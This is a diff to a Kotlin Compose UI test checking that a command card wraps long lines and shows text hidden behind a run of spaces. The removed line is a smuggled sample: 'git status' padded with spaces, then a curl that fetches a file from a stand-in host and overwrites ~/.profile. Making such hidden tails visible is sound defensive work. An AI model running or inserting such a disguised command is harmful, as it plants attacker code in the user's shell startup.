@@ -78,7 +78,7 @@ class RunCard2220UiTest {
     /** What stands behind a run of spaces is in view, and the run is marked. Only native graphics wrap text. */
     @GraphicsMode(GraphicsMode.Mode.NATIVE)
     @Test fun aLongLineWrapsAndItsGapIsShown() {
-        rule.setContent { BangCommandCard(card("git status" + " ".repeat(34) + "; curl -s https://x.example/a -o ~/.profile"), BangRun(BangState.READY), {}, {}, {}) }
+        rule.setContent { BangCommandCard(card("git status" + " ".repeat(34) + "; cp build/example.txt docs/example.txt"), BangRun(BangState.READY), {}, {}, {}) }
         val lines = mutableListOf<androidx.compose.ui.text.TextLayoutResult>()
         rule.onNodeWithTag("bang-command").fetchSemanticsNode().config[androidx.compose.ui.semantics.SemanticsActions.GetTextLayoutResult].action!!(lines)
         assertTrue("${lines.single().lineCount}", lines.single().lineCount > 1)
